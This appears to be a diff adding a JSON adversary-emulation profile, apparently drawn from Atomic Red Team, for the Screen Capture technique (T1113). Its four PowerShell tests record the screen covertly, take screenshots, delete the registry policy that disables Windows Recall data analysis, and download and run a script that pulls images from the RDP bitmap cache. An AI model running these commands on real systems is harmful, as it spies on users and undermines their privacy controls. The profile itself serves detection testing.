@@ -1,0 +1,50 @@
+{
+  "profile_id": "profile_t1113",
+  "name": "T1113: Screen Capture",
+  "tactical_phase": "Host Validation",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1113.",
+  "technique_ids": [
+    "T1113"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1113",
+      "technique_name": "Screen Capture",
+      "name": "Windows Screencapture",
+      "auto_generated_guid": "3c898f62-626c-47d5-aad2-6de873d69153",
+      "executor": "powershell",
+      "command": "cmd /c start /b psr.exe /start /output #{output_file} /sc 1 /gui 0 /stopevent 12\nAdd-Type -MemberDefinition '[DllImport(\"user32.dll\")] public static extern void mouse_event(int flags, int dx, int dy, int cButtons, int info);' -Name U32 -Namespace W;\n[W.U32]::mouse_event(0x02 -bor 0x04 -bor 0x01, 0, 0, 0, 0);\ncmd /c \"timeout #{recording_time} > NULL && psr.exe /stop\"\n"
+    },
+    {
+      "technique_id": "T1113",
+      "technique_name": "Screen Capture",
+      "name": "Windows Screen Capture (CopyFromScreen)",
+      "auto_generated_guid": "e9313014-985a-48ef-80d9-cde604ffc187",
+      "executor": "powershell",
+      "command": "Add-Type -AssemblyName System.Windows.Forms\n$screen = [Windows.Forms.SystemInformation]::VirtualScreen\n$bitmap = New-Object Drawing.Bitmap $screen.Width, $screen.Height\n$graphic = [Drawing.Graphics]::FromImage($bitmap)\n$graphic.CopyFromScreen($screen.Left, $screen.Top, 0, 0, $bitmap.Size)\n$bitmap.Save(\"#{output_file}\")\n"
+    },
+    {
+      "technique_id": "T1113",
+      "technique_name": "Screen Capture",
+      "name": "Windows Recall Feature Enabled - DisableAIDataAnalysis Value Deleted",
+      "auto_generated_guid": "5a496325-0115-4274-8eb9-755b649ad0fb",
+      "executor": "powershell",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Policies\\Microsoft\\Windows\\WindowsAI\" /v DisableAIDataAnalysis /t REG_DWORD /d 0 /f\nreg delete \"HKEY_CURRENT_USER\\Software\\Policies\\Microsoft\\Windows\\WindowsAI\" /v DisableAIDataAnalysis /f\n"
+    },
+    {
+      "technique_id": "T1113",
+      "technique_name": "Screen Capture",
+      "name": "RDP Bitmap Cache Extraction via bmc-tools",
+      "auto_generated_guid": "98f19852-7348-4f99-9e15-6ff4320464c7",
+      "executor": "powershell",
+      "command": "$url = 'https://raw.githubusercontent.com/ANSSI-FR/bmc-tools/master/bmc-tools.py'\n$toolsDir = \"$env:TEMP\\bmc-tools.py\"\n \n# create output directory\nNew-Item -ItemType Directory -Path #{output_dir} -Force | Out-Null\n\n# python script download\n& curl.exe -L $url --output $toolsDir\n \n# execution step\nif (Test-Path $toolsDir) { python $toolsDir -s \"#{cache_path}\" -d #{output_dir} -b }\n"
+    }
+  ]
+}
